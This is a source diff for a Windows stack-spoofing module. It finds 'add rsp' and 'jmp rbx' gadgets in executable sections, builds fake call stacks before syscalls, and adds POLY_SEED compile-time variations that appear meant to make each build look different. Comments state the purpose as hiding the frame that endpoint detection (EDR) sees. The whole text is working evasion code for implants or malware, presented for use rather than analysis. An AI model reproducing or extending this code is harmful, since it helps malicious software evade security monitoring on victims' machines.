@@ -84,7 +84,12 @@ static BOOL FindAddRspGadgets(PBYTE pBase) {
     DWORD count = pdataDir.Size / sizeof(RUNTIME_FUNCTION);
     g_AddRspCount = 0;
 
-    for (DWORD i = 0; i < count && g_AddRspCount < SPOOF_POOL_MAX; i++) {
+    for (DWORD step = 0; step < count && g_AddRspCount < SPOOF_POOL_MAX; step++) {
+#if (POLY_SEED & 1)
+        DWORD i = count - 1 - step;
+#else
+        DWORD i = step;
+#endif
         DWORD funcSize = pRF[i].EndAddress - pRF[i].BeginAddress;
         if (funcSize < 5 || funcSize > 256) continue;
 
@@ -131,23 +136,35 @@ static BOOL FindJmpRbxGadgets(PBYTE pBase) {
     DWORD rfCount = pdataDir.Size / sizeof(RUNTIME_FUNCTION);
     g_JmpRbxCount = 0;
 
-    PIMAGE_SECTION_HEADER pSec = IMAGE_FIRST_SECTION(pNt);
-    for (int s = 0; s < pNt->FileHeader.NumberOfSections && g_JmpRbxCount < SPOOF_POOL_MAX; s++, pSec++) {
+    PIMAGE_SECTION_HEADER pSecBase = IMAGE_FIRST_SECTION(pNt);
+    int numSec = pNt->FileHeader.NumberOfSections;
+    for (int step = 0; step < numSec && g_JmpRbxCount < SPOOF_POOL_MAX; step++) {
+#if (POLY_SEED & 2)
+        int s = numSec - 1 - step;
+#else
+        int s = step;
+#endif
+        PIMAGE_SECTION_HEADER pSec = pSecBase + s;
         if (!(pSec->Characteristics & IMAGE_SCN_MEM_EXECUTE)) continue;
 
         PBYTE pSecData = pBase + pSec->VirtualAddress;
         DWORD secSize = pSec->Misc.VirtualSize;
 
         for (DWORD j = 0; j + 1 < secSize && g_JmpRbxCount < SPOOF_POOL_MAX; j++) {
-            if (pSecData[j] != 0xFF || pSecData[j + 1] != 0xE3) continue;
+#if (POLY_SEED & 4)
+            DWORD idx = secSize - 2 - j;
+#else
+            DWORD idx = j;
+#endif
+            if (pSecData[idx] != 0xFF || pSecData[idx + 1] != 0xE3) continue;
 
-            DWORD rva = (DWORD)((pSecData + j) - pBase);
+            DWORD rva = (DWORD)((pSecData + idx) - pBase);
             for (DWORD k = 0; k < rfCount; k++) {
                 if (rva >= pRF[k].BeginAddress && rva < pRF[k].EndAddress) {
                     if (pRF[k].UnwindData & 1) break;
                     DWORD allocDelta = 0, totalDelta = 0;
                     if (!ParseUnwind(pBase, pRF[k].UnwindData, &allocDelta, &totalDelta)) break;
-                    g_JmpRbxPool[g_JmpRbxCount]  = pSecData + j;
+                    g_JmpRbxPool[g_JmpRbxCount]  = pSecData + idx;
                     g_JmpRbxDelta[g_JmpRbxCount] = allocDelta;
                     g_JmpRbxCount++;
                     break;
@@ -198,7 +215,12 @@ BOOL StackSpoof_Init(void) {
      * acceptable: root before the zone (d1+d2<0x18, rare).  If no gadget
      * satisfies the constraint, fall back to the first available — execution
      * stays correct, only the EDR-visible root frame is suboptimal. */
-    for (ULONG i = 0; i < g_AddRspCount && g_SpoofPoolCount < SPOOF_POOL_MAX; i++) {
+    for (ULONG step = 0; step < g_AddRspCount && g_SpoofPoolCount < SPOOF_POOL_MAX; step++) {
+#if (POLY_SEED & 8)
+        ULONG i = g_AddRspCount - 1 - step;
+#else
+        ULONG i = step;
+#endif
         DWORD d1     = g_AddRspDelta[i];
         PVOID jmpRbx = g_JmpRbxPool[0];
         DWORD d2     = g_JmpRbxDelta[0];
@@ -244,7 +266,14 @@ void StackSpoof_Cleanup(void) {
  * and restores rcx/rdx/r8/r9 around this call so syscall args are intact. */
 void StackSpoof_CopyRandomConfig(void) {
     if (g_SpoofPoolCount == 0) return;
+#if (POLY_SEED & 16)
+    /* 32-bit multiply-shift: index is strictly < poolCount. (A 64-bit
+     * product shifted by 32 is not bounded by poolCount.) */
+    ULONG r32 = (ULONG)__rdtsc();
+    ULONG index = (ULONG)(((ULONG64)r32 * (ULONG64)g_SpoofPoolCount) >> 32);
+#else
     ULONG index = (ULONG)(__rdtsc() % (ULONG64)g_SpoofPoolCount);
+#endif
     custom_memcpy(g_SpoofSyntheticStack, g_SpoofConfigPool[index].stack,
                   sizeof(g_SpoofConfigPool[0].stack));
 }
